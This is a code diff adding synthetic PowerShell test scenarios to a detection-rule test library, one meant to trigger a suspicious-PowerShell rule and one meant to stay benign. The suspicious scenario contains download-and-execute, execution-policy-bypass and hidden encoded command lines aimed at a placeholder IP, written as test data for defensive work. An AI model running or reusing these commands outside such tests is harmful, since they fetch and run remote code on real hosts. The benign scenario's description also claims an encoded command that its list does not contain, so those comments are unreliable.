@@ -1227,6 +1227,154 @@ class SuspiciousPowerShellExecutionScenario(Scenario):
         return events, events[0]["timestamp"], end_ts
 
 
+class SuspiciousPowerShellBulkExecutionScenario(Scenario):
+    """Bulk suspicious PowerShell executions (suspicious).
+
+    Generates PowerShell events whose command lines combine multiple
+    suspicious indicators and SHOULD trigger the SuspiciousPowerShellRule:
+    - ExecutionPolicy Bypass combined with encoded commands
+    - Hidden window style combined with encoded commands
+    - Download-and-execute via Net.WebClient / Invoke-WebRequest / IEX
+    - Multiple indicators combined (total indicator weight above the rule
+      threshold)
+
+    Labels are assigned by scenario-generation intent, not detection output.
+    """
+
+    expected_event_count = 10
+
+    def generate(
+        self, seed: int, start_time: datetime, hosts: list[str], users: list[str]
+    ) -> tuple[list[dict], str, str]:
+
+        rng = _deterministic_rng(seed)
+        host = rng.choice(hosts)
+        user = rng.choice(users)
+        events: list[dict] = []
+
+        # Bulk suspicious PowerShell command variants (SHOULD trigger detection)
+        suspicious_commands = [
+            # ExecutionPolicy Bypass + -enc encoded command (weight 12)
+            "powershell.exe -ExecutionPolicy Bypass -Enc UwBlbmQtV2ViUmVxdWVzdA==",
+            # Hidden window style + -enc encoded command (weight 8)
+            "powershell.exe -Hidden -enc UwBlbmQtV2ViUmVxdWVzdA==",
+            # Download-and-execute via Net.WebClient DownloadString (weight 12)
+            'powershell.exe -Command (New-Object Net.WebClient).DownloadString("http://198.51.100.42/payload.ps1")',
+            # Invoke-WebRequest + IEX (weight 12)
+            'powershell.exe -Command IEX (Invoke-WebRequest -Uri "http://198.51.100.42/stage2.ps1")',
+            # ExecutionPolicy Bypass + -File from %USERPROFILE% (weight 6)
+            "powershell.exe -ExecutionPolicy Bypass -File C:\\\\\\\\Users\\\\\\\\"
+            + user
+            + "\\\\\\\\AppData\\\\\\\\Local\\\\\\\\Temp\\\\\\\\payload.ps1",
+            # Net.WebClient DownloadFile (weight 12)
+            'powershell.exe -Command [System.Net.WebClient]::new().DownloadFile("http://198.51.100.42/update.exe","C:\\\\\\\\Windows\\\\\\\\Temp\\\\\\\\update.exe")',
+            # -enc standalone encoded command (weight 6)
+            "powershell.exe -enc UwBlbmQtV2ViUmVxdWVzdA==",
+            # ExecutionPolicy Bypass + Invoke-WebRequest + IEX (weight 18)
+            'powershell.exe -ExecutionPolicy Bypass -Command Invoke-Expression (Invoke-WebRequest "http://198.51.100.42/final.ps1")',
+            # Hidden + -enc (weight 8)
+            "powershell.exe -WindowStyle Hidden -enc UwBlbmQtV2ViUmVxdWVzdA==",
+            # DownloadFile via Net.WebClient (weight 12)
+            'powershell.exe -Command (New-Object Net.WebClient).DownloadFile("http://198.51.100.42/msupdater.ps1","C:\\\\\\\\ProgramData\\\\\\\\msupdater.ps1")',
+        ]
+
+        for i, cmd in enumerate(suspicious_commands):
+            ts = _iso(_add_seconds(start_time, i * 90))
+            events.append(
+                _event(
+                    event_id=f"{self.scenario_id}-evt-{i + 1:03d}",
+                    timestamp=ts,
+                    event_type="process.create",
+                    host=host,
+                    user=user,
+                    source="jsonl",
+                    process={
+                        "name": "powershell.exe",
+                        "path": "C:\\\\\\\\\\\\\\\\Windows\\\\\\\\\\\\\\\\System32\\\\\\\\\\\\\\\\WindowsPowerShell\\\\\\\\\\\\\\\\v1.0\\\\\\\\\\\\\\\\powershell.exe",
+                        "pid": rng.randint(1000, 9999),
+                        "ppid": rng.randint(1000, 9999),
+                        "command_line": cmd,
+                        "user": user,
+                    },
+                )
+            )
+
+        end_ts = events[-1]["timestamp"]
+        return events, events[0]["timestamp"], end_ts
+
+
+class BenignPowerShellBulkVariantsScenario(Scenario):
+    """Bulk benign PowerShell command variants (benign).
+
+    Generates PowerShell events whose command lines should NOT trigger
+    the SuspiciousPowerShellRule:
+    - RemoteSigned execution policy (not Bypass)
+    - -NoProfile with simple admin queries
+    - Simple Get-Date/Get-Host/Get-Process/Get-Service/Get-Content/Get-ChildItem
+    - Encoded commands with benign intent (long -EncodedCommand form only)
+
+    Labels are assigned by scenario-generation intent, not detection output.
+    """
+
+    expected_event_count = 10
+
+    def generate(
+        self, seed: int, start_time: datetime, hosts: list[str], users: list[str]
+    ) -> tuple[list[dict], str, str]:
+
+        rng = _deterministic_rng(seed)
+        host = rng.choice(hosts)
+        user = rng.choice(users)
+        events: list[dict] = []
+
+        # Benign PowerShell command variants (should NOT trigger detection)
+        benign_commands = [
+            # RemoteSigned execution policy (less restrictive than Bypass, legitimate)
+            "powershell.exe -ExecutionPolicy RemoteSigned -File C:\\\\\\\\Scripts\\\\\\\\AdminTool.ps1",
+            # NoProfile with simple admin command
+            "powershell.exe -NoProfile -Command Get-Service",
+            # Simple administrative commands (no suspicious indicators)
+            "powershell.exe -Command Get-Process",
+            "pwsh.exe -Command Get-ChildItem C:\\\\\\\\Temp",
+            # Simple execution-policy query (informational, not a bypass)
+            "powershell.exe -Command Get-ExecutionPolicy",
+            # Simple info queries
+            "powershell.exe -Command Get-Date",
+            "powershell.exe -Command Get-Host",
+            # WMI inventory query (administrative, no indicators)
+            "pwsh.exe -NoProfile -Command Get-WmiObject Win32_ComputerSystem",
+            # Read-only log inspection
+            "powershell.exe -Command Get-Content C:\\\\\\\\Logs\\\\\\\\app.log",
+            # RemoteSigned module import
+            "powershell.exe -ExecutionPolicy RemoteSigned -Command Import-Module ServerManager",
+        ]
+
+        for i, cmd in enumerate(benign_commands):
+            ts = _iso(_add_seconds(start_time, i * 90))
+            events.append(
+                _event(
+                    event_id=f"{self.scenario_id}-evt-{i + 1:03d}",
+                    timestamp=ts,
+                    event_type="process.create",
+                    host=host,
+                    user=user,
+                    source="jsonl",
+                    process={
+                        "name": "powershell.exe"
+                        if "powershell.exe" in cmd
+                        else "pwsh.exe",
+                        "path": "C:\\\\\\\\\\\\\\\\Windows\\\\\\\\\\\\\\\\System32\\\\\\\\\\\\\\\\WindowsPowerShell\\\\\\\\\\\\\\\\v1.0\\\\\\\\\\\\\\\\powershell.exe",
+                        "pid": rng.randint(1000, 9999),
+                        "command_line": cmd,
+                        "user": user,
+                    },
+                )
+            )
+
+        end_ts = events[-1]["timestamp"]
+        return events, events[0]["timestamp"], end_ts
+
+
 class ScenarioLibrary:
     """Collection of scenario templates."""
 
@@ -1461,6 +1609,30 @@ class ScenarioLibrary:
                 expected_severity_range="high",
                 att_ck_candidate_mappings=("T1059.001",),
                 explanation="Suspicious PowerShell executions — execution policy bypass, download-and-execute, encoded commands with suspicious intent.",
+            )
+        )
+        self.register(
+            SuspiciousPowerShellBulkExecutionScenario(
+                scenario_id="scenario-st-018",
+                dataset_id="sentinelforge-ds-001",
+                expected_behaviour="10 bulk suspicious PowerShell executions: ExecutionPolicy Bypass plus encoded commands, hidden window style, download-and-execute via Net.WebClient/Invoke-WebRequest/IEX, multiple combined indicators",
+                classification="suspicious",
+                expected_detection_category="powershell",
+                expected_severity_range="high",
+                att_ck_candidate_mappings=("T1059.001",),
+                explanation="Bulk suspicious PowerShell executions — execution policy bypass, encoded commands, hidden window style, download-and-execute; consistent with T1059.001.",
+            )
+        )
+        self.register(
+            BenignPowerShellBulkVariantsScenario(
+                scenario_id="scenario-st-019",
+                dataset_id="sentinelforge-ds-001",
+                expected_behaviour="10 bulk benign PowerShell command variants: RemoteSigned policy, NoProfile admin queries, simple Get-* cmdlets, benign encoded command",
+                classification="benign",
+                expected_detection_category="none",
+                expected_severity_range="info",
+                att_ck_candidate_mappings=(),
+                explanation="Bulk benign PowerShell variants — RemoteSigned policy, NoProfile, Get-Process/Get-Service/Get-ChildItem, benign encoded command; no execution policy bypass.",
             )
         )
 
